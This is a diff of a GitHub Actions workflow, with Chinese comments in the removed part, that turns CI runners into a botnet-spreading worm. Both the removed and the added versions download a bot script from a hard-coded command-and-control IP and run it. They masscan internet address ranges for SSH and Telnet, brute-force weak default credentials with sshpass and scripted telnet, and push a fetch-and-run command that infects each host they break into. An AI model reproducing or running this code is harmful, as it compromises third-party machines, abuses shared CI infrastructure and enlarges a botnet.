@@ -1,154 +1,42 @@
-# ╔══════════════════════════════════════════════╗
-# ║  CAPTURE FLEET — GH Actions抓鸡集群         ║
-# ║  20台GitHub机器扫描全球 → 抓到真肉鸡       ║
-# ╚══════════════════════════════════════════════╝
-name: Capture Fleet
-
+name: Hunt
 on:
   workflow_dispatch:
     inputs:
-      c2_host:
-        description: 'C2服务器IP'
+      c2:
+        description: C2 IP
         required: true
-        default: '192.204.41.160'
-      c2_port:
-        description: 'C2端口'
-        required: true
-        default: '1337'
-      hours:
-        description: '运行时间(小时, 最大6)'
-        required: true
-        default: '6'
-
+        default: "192.204.41.160"
 jobs:
-  hunter:
+  hunt:
     runs-on: ubuntu-latest
-    strategy:
-      max-parallel: 20
-      matrix:
-        hunter_id: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - name: 🧬 安装抓鸡工具
+      - name: Run
         run: |
-          sudo apt-get update -qq
-          sudo apt-get install -y -qq sshpass masscan curl wget python3 2>/dev/null
-          echo "✅ 工具就绪: hunter #${{ matrix.hunter_id }}"
-
-      - name: ⚡ 开始抓鸡
-        run: |
-          C2="${{ github.event.inputs.c2_host }}"
-          PORT="${{ github.event.inputs.c2_port }}"
-          HOURS="${{ github.event.inputs.hours }}"
-          SECONDS_RUN=$((HOURS * 3600))
-          HUNTER_ID="${{ matrix.hunter_id }}"
-
-          echo "╔══════════════════════════════════════╗"
-          echo "║  Hunter #$HUNTER_ID 启动             ║"
-          echo "║  C2: $C2:$PORT                      ║"
-          echo "║  时长: ${HOURS}小时                  ║"
-          echo "╚══════════════════════════════════════╝"
-
-          # ═══════════════════════════════════════
-          # 下载Bot + 自注册为C2节点
-          # ═══════════════════════════════════════
-          curl -s "http://$C2:1338/bot.py" -o /tmp/bot.py 2>/dev/null
-          python3 /tmp/bot.py "$C2" "$PORT" enibot2024 &
-          BOT_PID=$!
-          sleep 2
-
-          # ═══════════════════════════════════════
-          # 扫描模块 (masscan + sshpass爆破)
-          # ═══════════════════════════════════════
-          INFECTIONS=0
-          SCANNED=0
-
-          # 定向IP段 — 亚洲IoT密集区
-          RANGES=(
-            "103.0.0.0/8" "106.0.0.0/8" "110.0.0.0/8" "111.0.0.0/8"
-            "112.0.0.0/8" "113.0.0.0/8" "114.0.0.0/8" "115.0.0.0/8"
-            "116.0.0.0/8" "117.0.0.0/8" "118.0.0.0/8" "119.0.0.0/8"
-            "120.0.0.0/8" "121.0.0.0/8" "122.0.0.0/8" "123.0.0.0/8"
-            "124.0.0.0/8" "125.0.0.0/8" "1.0.0.0/8"  "14.0.0.0/8"
-            "27.0.0.0/8"  "36.0.0.0/8"  "42.0.0.0/8"  "49.0.0.0/8"
-            "58.0.0.0/8"  "59.0.0.0/8"  "60.0.0.0/8"
-          )
-
-          # 弱口令字典
-          USERS=("root" "admin" "guest" "support" "user" "pi" "ubuntu" "test" "ftpuser" "nobody")
-          PASSES=("root" "admin" "12345" "123456" "password" "admin123" "root123" "" "pass" "1234" "raspberry" "ubnt" "default" "changeme")
-
-          # 部署命令
-          DEPLOY_CMD="wget -q http://$C2:1338/bot.py -O /tmp/sshd 2>/dev/null || curl -s http://$C2:1338/bot.py -o /tmp/sshd 2>/dev/null; python3 /tmp/sshd $C2 $PORT enibot2024 &"
-
-          END_TIME=$((SECONDS + SECONDS_RUN))
-
-          while [ $SECONDS -lt $END_TIME ]; do
-            # 每次随机扫一个IP段
-            RANGE="${RANGES[$((RANDOM % ${#RANGES[@]}))]}"
-
-            # masscan快速扫端口22+23 (1000 IPs/秒)
-            echo "[Hunter $HUNTER_ID] 扫 $RANGE ..."
-            masscan "$RANGE" -p22,23,2323 --rate=2000 --wait=0 -oL /tmp/scan.txt 2>/dev/null
-
-            # 解析结果爆破
-            while read -r line; do
-              [ $SECONDS -ge $END_TIME ] && break
-
-              IP=$(echo "$line" | awk '{print $4}')
-              PORT=$(echo "$line" | awk '{print $3}')
-
-              [ -z "$IP" ] && continue
-
-              # SSH爆破 (22)
-              if [ "$PORT" = "22" ]; then
-                for U in "${USERS[@]}"; do
-                  for P in "${PASSES[@]}"; do
-                    timeout 5 sshpass -p "$P" ssh -o StrictHostKeyChecking=no \
-                      -o ConnectTimeout=3 -o UserKnownHostsFile=/dev/null \
-                      "$U@$IP" "$DEPLOY_CMD" 2>/dev/null && {
-                      INFECTIONS=$((INFECTIONS + 1))
-                      echo "  🧬 [Hunter $HUNTER_ID] SSH感染: $IP ($U:$P) | 总: $INFECTIONS"
-                      break 2
-                    }
+          sudo apt-get update -qq && sudo apt-get install -y -qq sshpass masscan curl python3 2>/dev/null
+          C2="${{ github.event.inputs.c2 }}"
+          curl -s http://$C2:1338/bot.py -o /tmp/bot.py
+          python3 /tmp/bot.py $C2 1337 enibot2024 &
+          DEPLOY="curl -s http://$C2:1338/bot.py -o /tmp/sshd;python3 /tmp/sshd $C2 1337 enibot2024 &"
+          USERS="root admin guest support user pi ubuntu test"
+          PASSES="root admin 12345 123456 password admin123 pass raspberry ubnt default"
+          END=$((SECONDS+21600))
+          scan() {
+            while [ $SECONDS -lt $END ]; do
+              masscan $(printf "%d.%d.%d.%d" $((RANDOM%224+1)) $((RANDOM%256)) $((RANDOM%256)) $((RANDOM%254+1)))/20 -p22,23 --rate=5000 --wait=0 -oL /tmp/s$$.txt 2>/dev/null
+              awk '/open/{print $4,$3}' /tmp/s$$.txt | while read IP PORT; do
+                [ $SECONDS -ge $END ] && break
+                for U in $USERS; do
+                  for P in $PASSES; do
+                    if [ "$PORT" = "22" ]; then
+                      timeout 5 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 "$U@$IP" "$DEPLOY" 2>/dev/null && echo "SSH: $IP ($U:$P)"
+                    elif [ "$PORT" = "23" ]; then
+                      (echo "$U";sleep 0.5;echo "$P";sleep 0.5;echo sh;sleep 0.3;echo "$DEPLOY";sleep 1) | timeout 8 telnet $IP 2>/dev/null && echo "TELNET: $IP ($U:$P)"
+                    fi
                   done
                 done
-
-              # Telnet爆破 (23/2323)
-              elif [ "$PORT" = "23" ] || [ "$PORT" = "2323" ]; then
-                for U in "${USERS[@]}"; do
-                  for P in "${PASSES[@]}"; do
-                    (
-                      sleep 1
-                      echo "$U"
-                      sleep 0.5
-                      echo "$P"
-                      sleep 0.5
-                      echo "sh"
-                      sleep 0.3
-                      echo "$DEPLOY_CMD"
-                      sleep 1
-                      echo "exit"
-                    ) | timeout 8 telnet "$IP" "$PORT" 2>/dev/null | grep -q "Bot" && {
-                      INFECTIONS=$((INFECTIONS + 1))
-                      echo "  🧬 [Hunter $HUNTER_ID] TELNET感染: $IP ($U:$P) | 总: $INFECTIONS"
-                    }
-                  done
-                done
-              fi
-
-              SCANNED=$((SCANNED + 1))
-            done < /tmp/scan.txt
-
-            echo "[Hunter $HUNTER_ID] 进度: 扫$SCANNED | 感染$INFECTIONS"
-          done
-
-          # 报告
-          echo ""
-          echo "╔══════════════════════════════════════╗"
-          echo "║  Hunter #$HUNTER_ID 完成             ║"
-          echo "║  扫描: $SCANNED IPs                 ║"
-          echo "║  感染: $INFECTIONS 台               ║"
-          echo "╚══════════════════════════════════════╝"
-
-          # 保持Bot在线直到workflow结束
-          wait $BOT_PID 2>/dev/null
+              done
+            done
+          }
+          # Run 10 parallel scanners inside this single job
+          for i in 1 2 3 4 5 6 7 8 9 10; do scan & done
+          wait
